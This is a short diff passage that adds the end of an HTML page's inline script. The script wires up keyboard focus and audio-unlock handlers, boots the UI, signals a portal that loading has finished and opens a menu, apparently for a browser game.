+      if (!UI.isOpen() && document.activeElement !== inputEl && ev.key.length === 1 && !ev.ctrlKey && !ev.metaKey) focusInput();
+    });
+    document.addEventListener('touchstart', function () { A.unlock(); }, { passive: true });
+    document.addEventListener('mousedown', function () { A.unlock(); });
+
+    UI.boot(function () {
+      CE.Portal.loadingFinished();
+      toMenu();
+    });
+  }
+
+  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', boot);
+  else boot();
+})();
+
+</script>
+</body>
+</html>
